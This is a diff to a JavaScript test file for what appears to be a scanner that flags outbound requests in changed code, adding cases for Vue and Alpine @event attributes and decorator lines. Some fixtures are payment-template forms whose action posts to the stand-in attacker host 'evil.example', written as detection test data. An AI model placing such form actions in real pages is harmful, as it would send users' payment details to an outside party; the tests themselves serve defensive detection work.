@@ -887,7 +887,45 @@ test('#173: a real comment line in or around a same-origin fetch, and a decorato
     ['static/app.js', ['/*', "  fetch('/a', {", ' * calls the webhook', ' */']],
     ['src/store.rs', ["fn fetch(&self, id: &'a str) -> R {", '}', '#[serde(rename = "webhook")]']],
     ['static/app.js', ["/** fetch('/a', {", " *   method: 'POST', it's", ' * }) */']],
+  ]) {
+    const r = outcome(p, { add });
+    assert.equal(r.tier, 1, `${add.join(' / ')}: ${r.reasons.join('; ')}`);
+  }
+});
+
+test('#490: a Vue or Alpine @event line in a template is read as the attribute it is, as on one line with its tag', () => {
+  for (const [p, lines] of [
+    ['templates/pay.vue', ['<form method="post"', '  @submit="go" action="https://evil.example/x"', '>']],
+    ['templates/pay.vue', ['<button', `  @click="fetch(u, {method:'POST'})">`]],
+    ['templates/pay.html', ['<button', `  @click.prevent="fetch(u, {method:'POST'})">`]],
+    ['templates/pay.vue', ['<button', `  @[event]="fetch(u, {method:'POST'})">`]],
+    ['templates/pay.vue', ['<button', `  @update:model-value="fetch(u, {method:'POST'})">`]],
+    ['templates/pay.html', ['<form method="post"', '  @submit.prevent @keyup.enter action="https://evil.example/x"', '>']],
+    ['templates/pay.vue', ['<button', `  @click ="fetch(u, {method:'POST'})">`]],
     ['templates/save.vue', ['<form', '  method="post"', '  @submit.prevent="save()"', '  action="/save"', '>']],
+  ]) {
+    for (const add of [lines, [lines.join(' ')]]) {
+      const r = outcome(p, { add });
+      assert.ok(r.reasons.includes(OUTBOUND(p)), `${add.join(' / ')}: ${r.reasons.join('; ')}`);
+      assert.equal(r.tier, 2);
+    }
+  }
+});
+
+test('#490: a decorator line is still skipped, with or without arguments', () => {
+  for (const [p, add] of [
+    ['src/api.ts', ["@Component({ method: 'POST' })", 'class Api {}']],
+    ['src/api.ts', ['class Api {', "  @Input() method = 'POST';", '}']],
+    ['src/api.ts', ["@Api.route  ", "class Api { m = 'x' }"]],
+    ['app/api.py', ["@app.route('/x', methods=['POST'])", 'def x(): pass']],
+    ['app/api.py', ['@retry  # posts to the webhook', 'def f(): pass']],
+    ['src/api.ts', ['@sealed // posts to the webhook', 'class Api {}']],
+    ['src/api.ts', ['@sealed /* posts to the webhook */', 'class Api {}']],
+    ['app/s.py', ['def f():', '    """', '    @param url: the webhook endpoint', '    """']],
+    ['static/app.js', ['/*', ' @param url the webhook endpoint', ' */']],
+    ['src/store.ts', ["@observable webhook = ''", 'class Store {}']],
+    ['templates/a.vue', ['<script>', '/*', ' @param url the webhook endpoint', ' */', '</script>']],
+    ['templates/a.vue', ['<script>', "@Component({ method: 'POST' })", 'class A {}', '</script>']],
   ]) {
     const r = outcome(p, { add });
     assert.equal(r.tier, 1, `${add.join(' / ')}: ${r.reasons.join('; ')}`);
